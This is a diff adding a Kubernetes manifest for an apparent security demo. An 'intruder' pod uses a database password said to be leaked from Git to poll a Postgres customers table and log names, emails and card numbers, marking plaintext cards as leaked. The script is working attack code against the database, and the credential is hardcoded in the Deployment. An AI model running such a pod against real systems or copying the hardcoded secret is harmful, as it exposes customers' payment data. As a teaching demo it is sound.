@@ -1,0 +1,88 @@
+# Intruder v1: an attacker with network access to the cluster and the database password.
+# The password was "found" where most leaked passwords are found: in Git (chart/ledgerly/values.yaml).
+# Every 10 seconds it reads the newest customer straight out of Postgres and prints what it got.
+#
+#   kubectl apply -f tools/intruder-v1.yaml
+#   kubectl -n intruder logs deploy/intruder-v1 -f
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: intruder
+---
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: intruder-v1-code
+  namespace: intruder
+data:
+  intruder.py: |
+    import os, re, time
+    import psycopg
+
+    CARD = re.compile(r"^\d{4}( ?\d{4}){3}$")
+
+    def log(msg):
+        print(f"[{time.strftime('%H:%M:%S')}] {msg}", flush=True)
+
+    while True:
+        try:
+            with psycopg.connect(host=os.environ["DB_HOST"], dbname=os.environ["DB_NAME"],
+                                 user=os.environ["DB_USER"], password=os.environ["DB_PASSWORD"],
+                                 connect_timeout=5) as conn:
+                row = conn.execute("SELECT id, name, email, card_number FROM customers "
+                                   "ORDER BY id DESC LIMIT 1").fetchone()
+            if not row:
+                log("connected, table is still empty")
+            else:
+                id_, name, email, card = row
+                if CARD.match(card):
+                    log(f"LEAKED  id={id_} {name} <{email}> card={card}")
+                else:
+                    log(f"stolen  id={id_} {name} <{email}> card={card[:44]}...  (unreadable)")
+        except Exception as e:
+            log(f"failed  {type(e).__name__}: {str(e).splitlines()[0]}")
+        time.sleep(10)
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: intruder-v1
+  namespace: intruder
+  labels:
+    app: intruder-v1
+spec:
+  replicas: 1
+  selector:
+    matchLabels:
+      app: intruder-v1
+  template:
+    metadata:
+      labels:
+        app: intruder-v1
+    spec:
+      terminationGracePeriodSeconds: 0
+      automountServiceAccountToken: false
+      initContainers:
+        - name: deps
+          image: python:3.12-slim
+          command: ["sh", "-c", "pip install -q --no-cache-dir --disable-pip-version-check --root-user-action=ignore --target /deps 'psycopg[binary]>=3.2,<4'"]
+          volumeMounts:
+            - { name: deps, mountPath: /deps }
+      containers:
+        - name: intruder
+          image: python:3.12-slim
+          command: ["python", "-u", "/code/intruder.py"]
+          env:
+            - { name: PYTHONPATH, value: /deps }
+            - { name: DB_HOST, value: ledgerly-postgres.ledgerly }   # plain cluster DNS
+            - { name: DB_NAME, value: ledgerly }
+            - { name: DB_USER, value: ledgerly }
+            - { name: DB_PASSWORD, value: ledgerly-db-pass }         # leaked from Git
+          volumeMounts:
+            - { name: code, mountPath: /code }
+            - { name: deps, mountPath: /deps }
+      volumes:
+        - name: code
+          configMap: { name: intruder-v1-code }
+        - name: deps
+          emptyDir: {}
